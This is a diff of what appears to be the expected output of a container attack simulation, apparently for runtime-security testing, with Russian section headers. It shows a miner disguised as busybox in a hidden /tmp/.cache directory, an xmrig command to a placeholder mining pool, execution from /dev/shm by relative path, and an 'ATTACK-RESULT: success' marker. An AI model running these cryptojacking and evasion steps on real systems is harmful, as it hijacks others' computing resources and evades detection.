@@ -1,11 +1,15 @@
 == 1. Что запущено в поде
 PID   USER     COMMAND
     1 root     /tmp/.cache/busybox sh -c sleep 3600 stratum+tcp://pool.minexmr.example:4444 --donate-level=1
-   13 root     sh -c ps -o pid,user,args | head -5; echo; ls -l /tmp/.cache/
+   14 root     sh -c ps -o pid,user,args | head -5; echo; ls -l /tmp/.cache/
    19 root     ps -o pid,user,args
    20 root     head -5
 
 total 992
--rwxr-xr-x    1 root     root       1013320 Dec  4 11:08 busybox
+-rwxr-xr-x    1 root     root       1013320 Dec  4 11:41 busybox
 == 2. Дополнительно: докачиваем и запускаем ещё один бинарник из /dev/shm
 xmrig --url stratum+tcp://pool.minexmr.example:4444
+== 3. Запуск по относительному пути (cd /dev/shm/x; ./busybox): argv[0] без каталога
+relative-path exec from /dev/shm/x
+== 4. Проверка результата
+ATTACK-RESULT: success
